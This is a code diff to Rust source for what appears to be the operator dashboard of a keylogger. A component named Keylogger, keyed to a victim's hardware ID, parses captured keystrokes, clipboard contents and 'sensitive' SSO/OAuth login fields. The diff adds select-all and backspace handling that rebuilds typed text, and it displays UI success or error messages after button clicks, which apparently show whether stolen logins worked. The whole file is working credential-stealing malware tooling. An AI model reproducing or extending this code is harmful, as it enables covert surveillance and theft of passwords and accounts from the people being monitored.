@@ -28,6 +28,8 @@ enum BlockType {
     Window(String),
     Sensitive(String, String), // (window_title, field_type)
     Clipboard,
+    UiError(String, String), // (clicked_button, error_message)
+    UiSuccess(String, String), // (clicked_button, success_message)
     Unknown,
 }
 
@@ -100,6 +102,8 @@ fn filter_blocks(blocks: Vec<(BlockType, Vec<TextToken>)>, query: &str) -> Vec<(
             BlockType::Window(w) => w.to_lowercase().contains(&q),
             BlockType::Sensitive(w, f) => w.to_lowercase().contains(&q) || f.to_lowercase().contains(&q),
             BlockType::Clipboard => "clipboard copied".contains(&q),
+            BlockType::UiError(btn, err) => btn.to_lowercase().contains(&q) || err.to_lowercase().contains(&q),
+            BlockType::UiSuccess(btn, succ) => btn.to_lowercase().contains(&q) || succ.to_lowercase().contains(&q),
             BlockType::Unknown => false,
         };
         if header_matches {
@@ -179,60 +183,84 @@ fn process_smart_text(raw_text: &str) -> Vec<TextToken> {
 fn process_smart_text_char(raw_text: &str) -> Vec<TextToken> {
     let mut buffer: Vec<TextToken> = Vec::new();
     let mut i = 0;
+    let mut select_all_active = false;
     let chars: Vec<char> = raw_text.chars().collect();
     
     while i < chars.len() {
+        // Check if we are at a "[SELECT_ALL]" tag
+        if chars[i] == '[' && i + 11 < chars.len() 
+            && chars[i+1] == 'S' && chars[i+2] == 'E' && chars[i+3] == 'L' && chars[i+4] == 'E' 
+            && chars[i+5] == 'C' && chars[i+6] == 'T' && chars[i+7] == '_' && chars[i+8] == 'A' 
+            && chars[i+9] == 'L' && chars[i+10] == 'L' && chars[i+11] == ']' 
+        {
+            select_all_active = true;
+            i += 12;
+            continue;
+        }
+
         // Check if we are at a "[BACKSPACE]" tag
         if chars[i] == '[' && i + 10 < chars.len() 
             && chars[i+1] == 'B' && chars[i+2] == 'A' && chars[i+3] == 'C' && chars[i+4] == 'K' 
             && chars[i+5] == 'S' && chars[i+6] == 'P' && chars[i+7] == 'A' && chars[i+8] == 'C' 
             && chars[i+9] == 'E' && chars[i+10] == ']' 
         {
-            let mut popped_char = None;
-            let mut should_remove_last = false;
-            
-            if let Some(TextToken::Normal(ref mut text)) = buffer.last_mut() {
-                if let Some(c) = text.pop() {
-                    popped_char = Some(c);
-                }
-                should_remove_last = text.is_empty();
-            }
-            
-            if let Some(c) = popped_char {
-                buffer.push(TextToken::Erased(c.to_string()));
-                if should_remove_last {
-                    let len = buffer.len();
-                    if len >= 2 { // Buffer has the newly pushed Erased token and the empty Normal token at len-2
-                        buffer.remove(len - 2);
+            if select_all_active {
+                let mut temp_erased = Vec::new();
+                for token in buffer.drain(..) {
+                    match token {
+                        TextToken::Normal(t) => temp_erased.push(TextToken::Erased(t)),
+                        TextToken::Erased(t) => temp_erased.push(TextToken::Erased(t)),
                     }
                 }
+                buffer = temp_erased;
+                select_all_active = false;
             } else {
-                // Handle consecutive backspaces
-                if buffer.last().map(|t| matches!(t, TextToken::Erased(_))).unwrap_or(false) {
-                    // Find previous normal token to borrow from
-                    let mut char_to_prepend = None;
-                    let mut idx_to_remove = None;
-                    
-                    for j in (0..buffer.len()-1).rev() {
-                        if let TextToken::Normal(ref mut n_text) = buffer[j] {
-                            if let Some(c) = n_text.pop() {
-                                char_to_prepend = Some(c);
-                            }
-                            if n_text.is_empty() {
-                                idx_to_remove = Some(j);
-                            }
-                            break;
+                let mut popped_char = None;
+                let mut should_remove_last = false;
+                
+                if let Some(TextToken::Normal(ref mut text)) = buffer.last_mut() {
+                    if let Some(c) = text.pop() {
+                        popped_char = Some(c);
+                    }
+                    should_remove_last = text.is_empty();
+                }
+                
+                if let Some(c) = popped_char {
+                    buffer.push(TextToken::Erased(c.to_string()));
+                    if should_remove_last {
+                        let len = buffer.len();
+                        if len >= 2 { // Buffer has the newly pushed Erased token and the empty Normal token at len-2
+                            buffer.remove(len - 2);
                         }
                     }
-                    
-                    if let Some(c) = char_to_prepend {
-                        if let Some(TextToken::Erased(ref mut text)) = buffer.last_mut() {
-                            text.insert(0, c);
+                } else {
+                    // Handle consecutive backspaces
+                    if buffer.last().map(|t| matches!(t, TextToken::Erased(_))).unwrap_or(false) {
+                        // Find previous normal token to borrow from
+                        let mut char_to_prepend = None;
+                        let mut idx_to_remove = None;
+                        
+                        for j in (0..buffer.len()-1).rev() {
+                            if let TextToken::Normal(ref mut n_text) = buffer[j] {
+                                if let Some(c) = n_text.pop() {
+                                    char_to_prepend = Some(c);
+                                }
+                                if n_text.is_empty() {
+                                    idx_to_remove = Some(j);
+                                }
+                                break;
+                            }
                         }
-                    }
-                    
-                    if let Some(idx) = idx_to_remove {
-                        buffer.remove(idx);
+                        
+                        if let Some(c) = char_to_prepend {
+                            if let Some(TextToken::Erased(ref mut text)) = buffer.last_mut() {
+                                text.insert(0, c);
+                            }
+                        }
+                        
+                        if let Some(idx) = idx_to_remove {
+                            buffer.remove(idx);
+                        }
                     }
                 }
             }
@@ -254,7 +282,19 @@ fn process_smart_text_char(raw_text: &str) -> Vec<TextToken> {
                 if let Some(ej) = end_idx {
                     let tag: String = chars[i..=ej].iter().collect();
                     if tag == "[TAB]" || tag == "[ESC]" || tag == "[DEL]" {
-                        buffer.push(TextToken::Normal(tag));
+                        if tag == "[DEL]" && select_all_active {
+                            let mut temp_erased = Vec::new();
+                            for token in buffer.drain(..) {
+                                match token {
+                                    TextToken::Normal(t) => temp_erased.push(TextToken::Erased(t)),
+                                    TextToken::Erased(t) => temp_erased.push(TextToken::Erased(t)),
+                                }
+                            }
+                            buffer = temp_erased;
+                        } else {
+                            buffer.push(TextToken::Normal(tag));
+                        }
+                        select_all_active = false;
                         i = ej + 1;
                         is_special = true;
                     }
@@ -263,6 +303,18 @@ fn process_smart_text_char(raw_text: &str) -> Vec<TextToken> {
             
             if !is_special {
                 let c = chars[i];
+                if select_all_active {
+                    let mut temp_erased = Vec::new();
+                    for token in buffer.drain(..) {
+                        match token {
+                            TextToken::Normal(t) => temp_erased.push(TextToken::Erased(t)),
+                            TextToken::Erased(t) => temp_erased.push(TextToken::Erased(t)),
+                        }
+                    }
+                    buffer = temp_erased;
+                    select_all_active = false;
+                }
+                
                 if let Some(TextToken::Normal(ref mut text)) = buffer.last_mut() {
                     text.push(c);
                 } else {
@@ -308,19 +360,33 @@ fn parse_keystrokes(raw: &str) -> Vec<(BlockType, Vec<TextToken>)> {
     while current_pos < raw.len() {
         let win_start = raw[current_pos..].find("\n\n[Active Window: ");
         let clip_start = raw[current_pos..].find("\n\n[Clipboard Base64: ");
+        let err_start = raw[current_pos..].find("\n[UI ERROR DETECTED");
+        let succ_start = raw[current_pos..].find("\n[UI SUCCESS DETECTED");
         
         // Find the next closest tag
         let mut next_tag_idx = raw.len();
-        let mut is_win_tag = false;
+        let mut tag_type = 0; // 0 = None, 1 = Window, 2 = Clipboard, 3 = UI Error, 4 = UI Success
         
         if let Some(w_idx) = win_start {
             next_tag_idx = current_pos + w_idx;
-            is_win_tag = true;
+            tag_type = 1;
         }
         if let Some(c_idx) = clip_start {
             if current_pos + c_idx < next_tag_idx {
                 next_tag_idx = current_pos + c_idx;
-                is_win_tag = false;
+                tag_type = 2;
+            }
+        }
+        if let Some(e_idx) = err_start {
+            if current_pos + e_idx < next_tag_idx {
+                next_tag_idx = current_pos + e_idx;
+                tag_type = 3;
+            }
+        }
+        if let Some(s_idx) = succ_start {
+            if current_pos + s_idx < next_tag_idx {
+                next_tag_idx = current_pos + s_idx;
+                tag_type = 4;
             }
         }
 
@@ -336,7 +402,7 @@ fn parse_keystrokes(raw: &str) -> Vec<(BlockType, Vec<TextToken>)> {
 
         current_pos = next_tag_idx;
 
-        if is_win_tag {
+        if tag_type == 1 {
             let tag_start = current_pos + "\n\n[Active Window: ".len();
             if let Some(end_idx) = raw[tag_start..].find("]\n") {
                 let full_title = raw[tag_start..tag_start + end_idx].to_string();
@@ -357,13 +423,14 @@ fn parse_keystrokes(raw: &str) -> Vec<(BlockType, Vec<TextToken>)> {
                 // Find next tag to determine content length
                 let next_win = raw[content_start..].find("\n\n[Active Window: ");
                 let next_clip = raw[content_start..].find("\n\n[Clipboard Base64: ");
+                let next_err = raw[content_start..].find("\n[UI ERROR DETECTED");
+                let next_succ = raw[content_start..].find("\n[UI SUCCESS DETECTED");
                 
-                let next_block_dist = match (next_win, next_clip) {
-                    (Some(w), Some(c)) => w.min(c),
-                    (Some(w), None) => w,
-                    (None, Some(c)) => c,
-                    (None, None) => raw.len() - content_start,
-                };
+                let mut next_block_dist = raw.len() - content_start;
+                if let Some(w) = next_win { next_block_dist = next_block_dist.min(w); }
+                if let Some(c) = next_clip { next_block_dist = next_block_dist.min(c); }
+                if let Some(e) = next_err { next_block_dist = next_block_dist.min(e); }
+                if let Some(s) = next_succ { next_block_dist = next_block_dist.min(s); }
                 
                 let content = raw[content_start..content_start + next_block_dist].to_string();
                 blocks.push((b_type, process_smart_text_char(&content)));
@@ -371,7 +438,7 @@ fn parse_keystrokes(raw: &str) -> Vec<(BlockType, Vec<TextToken>)> {
             } else {
                 current_pos += 1; // Parse error, move forward to prevent infinite loop
             }
-        } else {
+        } else if tag_type == 2 {
             // Clipboard tag
             let tag_start = current_pos + "\n\n[Clipboard Base64: ".len();
             if let Some(end_idx) = raw[tag_start..].find("]\n") {
@@ -385,6 +452,60 @@ fn parse_keystrokes(raw: &str) -> Vec<(BlockType, Vec<TextToken>)> {
                     }
                 };
                 blocks.push((BlockType::Clipboard, vec![TextToken::Normal(decoded)]));
+                current_pos = tag_start + end_idx + 2;
+            } else {
+                current_pos += 1;
+            }
+        } else if tag_type == 3 {
+            // UI Error tag: "\n[UI ERROR DETECTED (After clicking '...'): ...]\n"
+            let tag_start = current_pos + "\n[UI ERROR DETECTED".len();
+            if let Some(end_idx) = raw[tag_start..].find("]\n") {
+                let error_raw = raw[tag_start..tag_start + end_idx].to_string();
+                
+                let click_name = if let Some(open_paren) = error_raw.find("(After clicking '") {
+                    if let Some(close_paren) = error_raw[open_paren..].find("'): ") {
+                        error_raw[open_paren + 17..open_paren + close_paren].to_string()
+                    } else {
+                        "Button".to_string()
+                    }
+                } else {
+                    "Button".to_string()
+                };
+
+                let err_msg = if let Some(sep) = error_raw.find("): ") {
+                    error_raw[sep + 3..].to_string()
+                } else {
+                    error_raw.replace("(After clicking '", "").replace("')", "")
+                };
+
+                blocks.push((BlockType::UiError(click_name, err_msg), vec![]));
+                current_pos = tag_start + end_idx + 2;
+            } else {
+                current_pos += 1;
+            }
+        } else if tag_type == 4 {
+            // UI Success tag: "\n[UI SUCCESS DETECTED (After clicking '...'): ...]\n"
+            let tag_start = current_pos + "\n[UI SUCCESS DETECTED".len();
+            if let Some(end_idx) = raw[tag_start..].find("]\n") {
+                let success_raw = raw[tag_start..tag_start + end_idx].to_string();
+                
+                let click_name = if let Some(open_paren) = success_raw.find("(After clicking '") {
+                    if let Some(close_paren) = success_raw[open_paren..].find("'): ") {
+                        success_raw[open_paren + 17..open_paren + close_paren].to_string()
+                    } else {
+                        "Button".to_string()
+                    }
+                } else {
+                    "Button".to_string()
+                };
+
+                let succ_msg = if let Some(sep) = success_raw.find("): ") {
+                    success_raw[sep + 3..].to_string()
+                } else {
+                    success_raw.replace("(After clicking '", "").replace("')", "")
+                };
+
+                blocks.push((BlockType::UiSuccess(click_name, succ_msg), vec![]));
                 current_pos = tag_start + end_idx + 2;
             } else {
                 current_pos += 1;
@@ -682,12 +803,12 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "flex flex-col gap-2 group",
                                             div {
-                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(59,130,246,0.1)] border border-[rgba(59,130,246,0.2)] w-fit backdrop-blur-sm",
-                                                Clipboard { size: 11, class: "text-blue-400 opacity-90" }
-                                                span { class: "text-[11px] font-bold text-blue-400 transition-colors", "CLIPBOARD COPIED" }
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(59,130,246,0.04)] border border-[rgba(59,130,246,0.1)] w-fit backdrop-blur-sm",
+                                                Clipboard { size: 10, class: "text-blue-400 opacity-70" }
+                                                span { class: "text-[10px] uppercase font-bold tracking-wider text-blue-400/80", "Clipboard Captured" }
                                             }
                                             div {
-                                                class: "text-[13px] text-blue-300 whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-blue-500/30 font-mono leading-relaxed opacity-90 bg-blue-500/5 p-2 rounded-r-md",
+                                                class: "text-[12px] text-blue-200/90 whitespace-pre-wrap pl-3 ml-1 border-l border-blue-500/20 font-mono leading-relaxed bg-[rgba(59,130,246,0.02)] p-2 rounded",
                                                 for token in content {
                                                     {
                                                         match token {
@@ -703,12 +824,12 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "flex flex-col gap-2 group",
                                             div {
-                                                class: format!("inline-flex items-center gap-2 px-2.5 py-1 rounded-md border w-fit backdrop-blur-sm {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "bg-[rgba(99,102,241,0.1)] border-[rgba(99,102,241,0.2)]" } else { "bg-[rgba(16,185,129,0.1)] border-[rgba(16,185,129,0.2)]" }),
-                                                Lock { size: 11, class: format!("opacity-90 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }) }
-                                                span { class: format!("text-[11px] font-bold transition-colors {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }), "{window} - {field_type} FIELD" }
+                                                class: format!("inline-flex items-center gap-2 px-2 py-0.5 rounded border w-fit backdrop-blur-sm {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "bg-[rgba(99,102,241,0.04)] border-[rgba(99,102,241,0.1)]" } else { "bg-[rgba(16,185,129,0.04)] border-[rgba(16,185,129,0.1)]" }),
+                                                Lock { size: 10, class: format!("opacity-70 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }) }
+                                                span { class: format!("text-[10px] uppercase font-bold tracking-wider {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400/80" } else { "text-emerald-400/80" }), "{window} • {field_type} Input" }
                                             }
                                             div {
-                                                class: format!("text-[13px] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 font-mono leading-relaxed opacity-100 font-bold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-300 border-indigo-500/30" } else { "text-emerald-300 border-emerald-500/30" }),
+                                                class: format!("text-[12px] whitespace-pre-wrap pl-3 ml-1 border-l font-mono leading-relaxed font-semibold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-200/90 border-indigo-500/20" } else { "text-emerald-200/90 border-emerald-500/20" }),
                                                 for token in content {
                                                     {
                                                         match token {
@@ -724,12 +845,12 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "flex flex-col gap-2 group",
                                             div {
-                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(255,255,255,0.03)] border border-[rgba(255,255,255,0.05)] w-fit backdrop-blur-sm",
-                                                AppWindow { size: 11, class: "text-[var(--text-secondary)] opacity-80" }
-                                                span { class: "text-[11px] font-medium text-[var(--text-secondary)] group-hover:text-[var(--text-primary)] transition-colors", "{window}" }
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(255,255,255,0.02)] border border-[rgba(255,255,255,0.04)] w-fit backdrop-blur-sm",
+                                                AppWindow { size: 10, class: "text-[var(--text-secondary)] opacity-60" }
+                                                span { class: "text-[10px] font-medium tracking-wide text-[var(--text-secondary)] group-hover:text-[var(--text-primary)] transition-colors", "{window}" }
                                             }
                                             div {
-                                                class: "text-[13px] text-[var(--text-primary)] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-[rgba(255,255,255,0.05)] font-mono leading-relaxed opacity-90",
+                                                class: "text-[12px] text-[var(--text-primary)]/80 whitespace-pre-wrap pl-3 ml-1 border-l border-[rgba(255,255,255,0.04)] font-mono leading-relaxed",
                                                 for token in content {
                                                     {
                                                         match token {
@@ -741,9 +862,39 @@ pub fn Keylogger(hwid: String) -> Element {
                                             }
                                         }
                                     },
+                                    BlockType::UiError(button_name, error_msg) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2 group",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(239,68,68,0.04)] border border-[rgba(239,68,68,0.15)] w-fit backdrop-blur-sm",
+                                                Trash2 { size: 10, class: "text-red-400 opacity-80" }
+                                                span { class: "text-[10px] uppercase font-bold tracking-wider text-red-400/80", "UI Error Detected" }
+                                            }
+                                            div {
+                                                class: "text-[12px] text-red-300/90 whitespace-pre-wrap pl-3 ml-1 border-l border-red-500/20 font-mono leading-relaxed bg-[rgba(239,68,68,0.02)] p-2.5 rounded",
+                                                span { class: "text-[var(--text-secondary)] block text-[10px] uppercase font-semibold tracking-wider mb-1", "Triggered by clicking '{button_name}':" }
+                                                span { class: "font-semibold", "{error_msg}" }
+                                            }
+                                        }
+                                    },
+                                    BlockType::UiSuccess(button_name, success_msg) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2 group",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(16,185,129,0.04)] border border-[rgba(16,185,129,0.15)] w-fit backdrop-blur-sm",
+                                                CircleCheck { size: 10, class: "text-emerald-400 opacity-80" }
+                                                span { class: "text-[10px] uppercase font-bold tracking-wider text-emerald-400/80", "UI Success Detected" }
+                                            }
+                                            div {
+                                                class: "text-[12px] text-emerald-300/90 whitespace-pre-wrap pl-3 ml-1 border-l border-emerald-500/20 font-mono leading-relaxed bg-[rgba(16,185,129,0.02)] p-2.5 rounded",
+                                                span { class: "text-[var(--text-secondary)] block text-[10px] uppercase font-semibold tracking-wider mb-1", "Triggered by clicking '{button_name}':" }
+                                                span { class: "font-semibold", "{success_msg}" }
+                                            }
+                                        }
+                                    },
                                     BlockType::Unknown => rsx! {
                                         div {
-                                            class: "text-[13px] text-[var(--text-primary)] whitespace-pre-wrap pl-3 ml-1.5 font-mono leading-relaxed opacity-70",
+                                            class: "text-[12px] text-[var(--text-primary)]/70 whitespace-pre-wrap pl-3 ml-1 font-mono leading-relaxed",
                                             for token in content {
                                                 {
                                                     match token {
@@ -781,12 +932,12 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "flex flex-col gap-2",
                                             div {
-                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(59,130,246,0.1)] border border-[rgba(59,130,246,0.2)] w-fit",
-                                                Clipboard { size: 11, class: "text-blue-400 opacity-80" }
-                                                span { class: "text-[11px] font-bold text-blue-400 opacity-90", "CLIPBOARD COPIED" }
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(59,130,246,0.04)] border border-[rgba(59,130,246,0.1)] w-fit",
+                                                Clipboard { size: 10, class: "text-blue-400 opacity-70" }
+                                                span { class: "text-[10px] uppercase font-bold tracking-wider text-blue-400/80", "Clipboard Captured" }
                                             }
                                             div {
-                                                class: "text-[13px] text-blue-300 whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-blue-500/30 font-mono leading-relaxed opacity-90 bg-blue-500/5 p-2 rounded-r-md",
+                                                class: "text-[12px] text-blue-200/90 whitespace-pre-wrap pl-3 ml-1 border-l border-blue-500/20 font-mono leading-relaxed bg-[rgba(59,130,246,0.02)] p-2 rounded",
                                                 for token in content {
                                                     {
                                                         match token {
@@ -802,12 +953,12 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "flex flex-col gap-2",
                                             div {
-                                                class: format!("inline-flex items-center gap-2 px-2.5 py-1 rounded-md border w-fit {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "bg-[rgba(99,102,241,0.1)] border-[rgba(99,102,241,0.2)]" } else { "bg-[rgba(16,185,129,0.1)] border-[rgba(16,185,129,0.2)]" }),
-                                                Lock { size: 11, class: format!("opacity-80 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }) }
-                                                span { class: format!("text-[11px] font-bold opacity-90 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }), "{window} - {field_type} FIELD" }
+                                                class: format!("inline-flex items-center gap-2 px-2 py-0.5 rounded border w-fit {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "bg-[rgba(99,102,241,0.04)] border-[rgba(99,102,241,0.1)]" } else { "bg-[rgba(16,185,129,0.04)] border-[rgba(16,185,129,0.1)]" }),
+                                                Lock { size: 10, class: format!("opacity-70 {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400" } else { "text-emerald-400" }) }
+                                                span { class: format!("text-[10px] uppercase font-bold tracking-wider {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-400/80" } else { "text-emerald-400/80" }), "{window} • {field_type} Input" }
                                             }
                                             div {
-                                                class: format!("text-[13px] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 font-mono leading-relaxed opacity-100 font-bold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-300 border-[rgba(99,102,241,0.3)]" } else { "text-emerald-300 border-[rgba(16,185,129,0.3)]" }),
+                                                class: format!("text-[12px] whitespace-pre-wrap pl-3 ml-1 border-l font-mono leading-relaxed font-semibold {}", if field_type.contains("SSO") || field_type.contains("OAUTH") { "text-indigo-200/90 border-[rgba(99,102,241,0.2)]" } else { "text-emerald-200/90 border-[rgba(16,185,129,0.2)]" }),
                                                 for token in content {
                                                     {
                                                         match token {
@@ -823,12 +974,12 @@ pub fn Keylogger(hwid: String) -> Element {
                                         div {
                                             class: "flex flex-col gap-2",
                                             div {
-                                                class: "inline-flex items-center gap-2 px-2.5 py-1 rounded-md bg-[rgba(255,191,36,0.05)] border border-[rgba(255,191,36,0.1)] w-fit",
-                                                Database { size: 11, class: "text-[#fbbf24] opacity-80" }
-                                                span { class: "text-[11px] font-medium text-[#fbbf24] opacity-90", "{window}" }
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(255,255,255,0.02)] border border-[rgba(255,255,255,0.04)] w-fit",
+                                                Database { size: 10, class: "text-[var(--text-secondary)] opacity-60" }
+                                                span { class: "text-[10px] font-medium tracking-wide text-[var(--text-secondary)]", "{window}" }
                                             }
                                             div {
-                                                class: "text-[13px] text-[#fbbf24] whitespace-pre-wrap pl-3 ml-1.5 border-l-2 border-[rgba(255,191,36,0.1)] font-mono leading-relaxed opacity-80",
+                                                class: "text-[12px] text-[var(--text-primary)]/80 whitespace-pre-wrap pl-3 ml-1 border-l border-[rgba(255,255,255,0.04)] font-mono leading-relaxed",
                                                 for token in content {
                                                     {
                                                         match token {
@@ -840,9 +991,39 @@ pub fn Keylogger(hwid: String) -> Element {
                                             }
                                         }
                                     },
+                                    BlockType::UiError(button_name, error_msg) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2 group",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(239,68,68,0.04)] border border-[rgba(239,68,68,0.15)] w-fit backdrop-blur-sm",
+                                                Trash2 { size: 10, class: "text-red-400 opacity-80" }
+                                                span { class: "text-[10px] uppercase font-bold tracking-wider text-red-400/80", "UI Error Detected" }
+                                            }
+                                            div {
+                                                class: "text-[12px] text-red-300/90 whitespace-pre-wrap pl-3 ml-1 border-l border-red-500/20 font-mono leading-relaxed bg-[rgba(239,68,68,0.02)] p-2.5 rounded",
+                                                span { class: "text-[var(--text-secondary)] block text-[10px] uppercase font-semibold tracking-wider mb-1", "Triggered by clicking '{button_name}':" }
+                                                span { class: "font-semibold", "{error_msg}" }
+                                            }
+                                        }
+                                    },
+                                    BlockType::UiSuccess(button_name, success_msg) => rsx! {
+                                        div {
+                                            class: "flex flex-col gap-2 group",
+                                            div {
+                                                class: "inline-flex items-center gap-2 px-2 py-0.5 rounded bg-[rgba(16,185,129,0.04)] border border-[rgba(16,185,129,0.15)] w-fit backdrop-blur-sm",
+                                                CircleCheck { size: 10, class: "text-emerald-400 opacity-80" }
+                                                span { class: "text-[10px] uppercase font-bold tracking-wider text-emerald-400/80", "UI Success Detected" }
+                                            }
+                                            div {
+                                                class: "text-[12px] text-emerald-300/90 whitespace-pre-wrap pl-3 ml-1 border-l border-emerald-500/20 font-mono leading-relaxed bg-[rgba(16,185,129,0.02)] p-2.5 rounded",
+                                                span { class: "text-[var(--text-secondary)] block text-[10px] uppercase font-semibold tracking-wider mb-1", "Triggered by clicking '{button_name}':" }
+                                                span { class: "font-semibold", "{success_msg}" }
+                                            }
+                                        }
+                                    },
                                     BlockType::Unknown => rsx! {
                                         div {
-                                            class: "text-[13px] text-[#fbbf24] whitespace-pre-wrap pl-3 ml-1.5 font-mono leading-relaxed opacity-60",
+                                            class: "text-[12px] text-[var(--text-primary)]/70 whitespace-pre-wrap pl-3 ml-1 font-mono leading-relaxed",
                                             for token in content {
                                                 {
                                                     match token {
